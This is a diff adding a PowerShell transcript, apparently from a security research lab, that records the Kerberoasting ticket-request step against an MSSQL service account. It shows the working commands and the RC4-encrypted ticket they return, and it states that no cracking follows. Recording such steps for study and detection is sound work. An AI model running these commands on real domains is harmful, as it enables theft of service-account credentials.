@@ -1,0 +1,26 @@
+**********************
+Windows PowerShell transcript start
+Start time: 20261018064825
+Username: AD\nhan2.user
+Machine: PC01 (Microsoft Windows NT 10.0.19045.0)
+**********************
+PS C:\Users\nhan2.user> # Phase: Kerberoast TGS Request
+PS C:\Users\nhan2.user> klist purge
+Target: 0:0x3e7
+All tickets purged.
+PS C:\Users\nhan2.user> Add-Type -AssemblyName System.IdentityModel
+PS C:\Users\nhan2.user> New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList "MSSQLSvc/db01.ad.rladpath.com:1433"
+SecurityKey: System.IdentityModel.Tokens.InMemorySymmetricSecurityKey
+Id: ...
+PS C:\Users\nhan2.user> klist
+#1> Client: nhan2.user @ AD.RLADPATH.COM
+    Server: MSSQLSvc/db01.ad.rladpath.com:1433 @ AD.RLADPATH.COM
+    KerbTicket Encryption Type: RSADSI RC4-HMAC(NT)
+    Ticket Flags 0x40810000 -> forwardable renewable name_canonicalize
+    Start Time: 10/18/2026 13:48:33 (local)
+    End Time:   10/18/2026 23:48:33 (local)
+PS C:\Users\nhan2.user> # TGS acquired from KDC; offline cracking is NOT performed in this research pipeline.
+**********************
+Windows PowerShell transcript end
+End time: 20261018064900
+**********************
